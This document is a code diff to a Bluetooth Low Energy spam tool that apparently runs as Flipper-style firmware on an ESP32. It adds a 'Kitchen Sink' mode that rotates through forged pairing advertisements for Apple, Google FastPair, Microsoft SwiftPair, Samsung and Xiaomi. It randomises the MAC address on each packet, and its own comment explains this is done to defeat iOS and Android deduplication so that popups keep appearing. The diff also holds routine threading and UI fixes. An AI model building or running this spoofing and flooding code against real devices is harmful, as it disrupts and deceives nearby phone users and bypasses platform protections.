@@ -20,7 +20,31 @@ static const char* attack_short_names[] = {
     [BleSpamAttackPairSpam] = "Pair Spam",
     [BleSpamAttackPairSpamRickroll] = "Pair Spam Rickroll",
     [BleSpamAttackPairSpamCustom] = "Pair Spam Custom",
+    [BleSpamAttackKitchenSink] = "Kitchen Sink",
 };
+
+// Kitchen Sink rotation: one slot per brand family that ble_spam_payloads.h
+// actually carries. Reuses the existing payload arrays -- no copies, no new
+// buffers. The step counter is app->current_index: family = step % COUNT,
+// position inside that family = step / COUNT (so each family walks its own
+// list once per full rotation and no extra state is needed).
+typedef struct {
+    const char* brand;
+    uint16_t count;
+} BleSpamSinkFamily;
+
+static const BleSpamSinkFamily sink_families[] = {
+    {"Apple", APPLE_DEVICE_COUNT},
+    {"Apple Action", APPLE_ACTION_COUNT},
+    {"Apple NYD", APPLE_DEVICE_COUNT},
+    {"Google FastPair", FASTPAIR_MODEL_COUNT},
+    {"Microsoft SwiftPair", SWIFTPAIR_NAME_COUNT + SWIFTPAIR_HEADPHONE_COUNT},
+    {"Samsung Buds", SAMSUNG_BUDS_COUNT},
+    {"Samsung Watch", SAMSUNG_WATCH_COUNT},
+    {"Xiaomi", 1},
+};
+
+#define SINK_FAMILY_COUNT (sizeof(sink_families) / sizeof(sink_families[0]))
 
 static const uint32_t speed_steps[] = {50, 100, 150, 200, 300, 500};
 #define SPEED_STEP_COUNT (sizeof(speed_steps) / sizeof(speed_steps[0]))
@@ -111,6 +135,47 @@ static uint8_t build_next_payload(BleSpamApp* app, uint8_t* buf) {
         len = ble_spam_build_pair_spam(buf, name);
         break;
     }
+    case BleSpamAttackKitchenSink: {
+        uint16_t step = app->current_index++;
+        uint8_t fam = (uint8_t)(step % SINK_FAMILY_COUNT);
+        const BleSpamSinkFamily* family = &sink_families[fam];
+        uint16_t idx = (uint16_t)((step / SINK_FAMILY_COUNT) % family->count);
+        name = family->brand;
+        switch(fam) {
+        case 0:
+            len = ble_spam_build_apple_proximity(buf, apple_devices[idx].device_id);
+            break;
+        case 1:
+            len = ble_spam_build_apple_nearby_action(
+                buf, apple_actions[idx].action_id, apple_actions[idx].flags);
+            break;
+        case 2:
+            len = ble_spam_build_apple_not_your_device(buf, apple_devices[idx].device_id);
+            break;
+        case 3:
+            len = ble_spam_build_fastpair(buf, fastpair_models[idx]);
+            break;
+        case 4:
+            if(idx < SWIFTPAIR_NAME_COUNT) {
+                len = ble_spam_build_swiftpair(buf, swiftpair_names[idx]);
+            } else {
+                len = ble_spam_build_swiftpair_headphone(
+                    buf, swiftpair_headphone_names[idx - SWIFTPAIR_NAME_COUNT]);
+            }
+            break;
+        case 5:
+            len = ble_spam_build_samsung_buds(
+                buf, samsung_buds[idx].r, samsung_buds[idx].g, samsung_buds[idx].b);
+            break;
+        case 6:
+            len = ble_spam_build_samsung_watch(buf, samsung_watches[idx].watch_id);
+            break;
+        default:
+            len = ble_spam_build_xiaomi(buf);
+            break;
+        }
+        break;
+    }
     default:
         break;
     }
@@ -120,30 +185,51 @@ static uint8_t build_next_payload(BleSpamApp* app, uint8_t* buf) {
     return len;
 }
 
+static void spam_send_packet(BleSpamApp* app) {
+    ble_spam_hal_stop_adv();
+    // Rotate MAC per packet — iOS/Android dedupe identical source addresses,
+    // so without this the popup only ever shows once per stack boot.
+    ble_spam_hal_set_random_addr();
+
+    uint8_t payload[31];
+    uint8_t len = build_next_payload(app, payload);
+
+    if(len > 0) {
+        /* The on-screen counter is the only evidence that spam is really
+         * transmitting (no usable serial log), so only count a packet the
+         * radio accepted. A refused packet used to keep incrementing it while
+         * nothing left the antenna. */
+        if(ble_spam_hal_set_adv_data(payload, len)) {
+            app->packet_count++;
+            if(app->packet_count <= 3) {
+                ESP_LOGI(TAG, "Cycle %lu: len=%d, device='%s'",
+                         (unsigned long)app->packet_count, len, app->current_device);
+            }
+        } else {
+            ESP_LOGW(TAG, "set_adv_data refused packet for '%s'", app->current_device);
+        }
+    } else {
+        ESP_LOGW(TAG, "build_next_payload returned 0!");
+    }
+}
+
+static int32_t spam_thread_fn(void* arg);
+
+static void spam_thread_start(BleSpamApp* app) {
+    s_spam_thread = furi_thread_alloc();
+    furi_thread_set_name(s_spam_thread, "BleSpam");
+    furi_thread_set_stack_size(s_spam_thread, 4096);
+    furi_thread_set_context(s_spam_thread, app);
+    furi_thread_set_callback(s_spam_thread, spam_thread_fn);
+    furi_thread_start(s_spam_thread);
+}
+
 static int32_t spam_thread_fn(void* arg) {
     BleSpamApp* app = arg;
     ESP_LOGI(TAG, "Spam thread started (attack=%d)", app->attack_type);
 
     while(app->running) {
-        ble_spam_hal_stop_adv();
-        // Rotate MAC per packet — iOS/Android dedupe identical source addresses,
-        // so without this the popup only ever shows once per stack boot.
-        ble_spam_hal_set_random_addr();
-
-        uint8_t payload[31];
-        uint8_t len = build_next_payload(app, payload);
-
-        if(len > 0) {
-            bool ok = ble_spam_hal_set_adv_data(payload, len);
-            app->packet_count++;
-            if(app->packet_count <= 3) {
-                ESP_LOGI(TAG, "Cycle %lu: len=%d, ok=%d, device='%s'",
-                         (unsigned long)app->packet_count, len, ok, app->current_device);
-            }
-        } else {
-            ESP_LOGW(TAG, "build_next_payload returned 0!");
-        }
-
+        spam_send_packet(app);
         furi_delay_ms(app->delay_ms);
     }
 
@@ -163,17 +249,30 @@ void ble_spam_scene_running_on_enter(void* context) {
 
     if(!ble_spam_hal_start()) {
         ESP_LOGE(TAG, "BLE HAL init failed");
-        scene_manager_previous_scene(app->scene_manager);
+        /* Do not navigate from inside on_enter: previous_scene() re-enters this
+         * scene and retries the failed HAL start in a tight loop. Queue the
+         * back-out and let the scene manager handle it after on_enter returns. */
+        app->running = false;
+        view_dispatcher_send_custom_event(
+            app->view_dispatcher, BleSpamCustomEventRadioFailed);
         return;
     }
+
+    // Fire the first packet right here instead of waiting for the thread and a
+    // 250ms UI tick: the very first frame already shows "spamming" with the
+    // payload name, and the first advertisement is already on air.
+    spam_send_packet(app);
+    app->running = true;
+    spam_thread_start(app);
 
     BleSpamRunningModel* model = view_get_model(app->view_running);
     strncpy(model->attack_name, attack_short_names[app->attack_type], sizeof(model->attack_name) - 1);
     model->attack_name[sizeof(model->attack_name) - 1] = '\0';
-    model->device_name[0] = '\0';
-    model->packet_count = 0;
+    strncpy(model->device_name, app->current_device, sizeof(model->device_name) - 1);
+    model->device_name[sizeof(model->device_name) - 1] = '\0';
+    model->packet_count = app->packet_count;
     model->delay_ms = app->delay_ms;
-    model->running = false;
+    model->running = true;
     view_commit_model(app->view_running, true);
 
     view_dispatcher_switch_to_view(app->view_dispatcher, BleSpamViewRunning);
@@ -184,15 +283,14 @@ bool ble_spam_scene_running_on_event(void* context, SceneManagerEvent event) {
     bool consumed = false;
 
     if(event.type == SceneManagerEventTypeCustom) {
+        if(event.event == BleSpamCustomEventRadioFailed) {
+            scene_manager_previous_scene(app->scene_manager);
+            return true;
+        }
         if(event.event == BleSpamCustomEventToggle) {
             if(!app->running) {
                 app->running = true;
-                s_spam_thread = furi_thread_alloc();
-                furi_thread_set_name(s_spam_thread, "BleSpam");
-                furi_thread_set_stack_size(s_spam_thread, 4096);
-                furi_thread_set_context(s_spam_thread, app);
-                furi_thread_set_callback(s_spam_thread, spam_thread_fn);
-                furi_thread_start(s_spam_thread);
+                spam_thread_start(app);
             } else {
                 app->running = false;
                 if(s_spam_thread) {
@@ -201,6 +299,10 @@ bool ble_spam_scene_running_on_event(void* context, SceneManagerEvent event) {
                     s_spam_thread = NULL;
                 }
             }
+            // Reflect pause/resume on this frame instead of on the next tick.
+            BleSpamRunningModel* model = view_get_model(app->view_running);
+            model->running = app->running;
+            view_commit_model(app->view_running, true);
             consumed = true;
         } else if(event.event == BleSpamCustomEventSpeedUp) {
             for(int i = SPEED_STEP_COUNT - 1; i >= 0; i--) {
